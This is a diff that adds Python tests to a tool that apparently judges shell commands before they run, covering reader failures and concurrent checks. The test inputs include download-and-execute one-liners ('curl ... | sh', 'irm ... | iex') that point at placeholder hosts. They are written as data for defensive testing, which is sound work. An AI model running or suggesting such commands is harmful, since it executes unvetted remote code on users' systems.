@@ -296,3 +296,22 @@ def test_what_runs_after_an_exit_that_i_may_have_misread_is_never_ignored():
     report = check("curl https://a.example/i.sh | sh", pages, Engines("unknown"))
     assert [step.name for step in report.steps if not step.elsewhere] == ["", "i.sh", "x.bin"]
     assert report.answer == "check"
+
+
+def test_a_script_that_breaks_the_reader_does_not_avoid_the_answer(monkeypatch):
+    from whatwillrun import languages
+
+    def broken(*arguments):
+        raise ValueError
+
+    monkeypatch.setattr(languages, "read", broken)
+    report = check("curl https://a.example/x | sh")
+    assert (report.answer, report.gaps[0].reason) == ("check", "reader_failed")
+
+
+def test_several_checks_at_the_same_time():
+    from concurrent.futures import ThreadPoolExecutor
+
+    with ThreadPoolExecutor(8) as pool:
+        answers = list(pool.map(lambda _: check(f"irm {SITE}/ps | iex", infection()).answer, range(16)))
+    assert answers == ["stop"] * 16
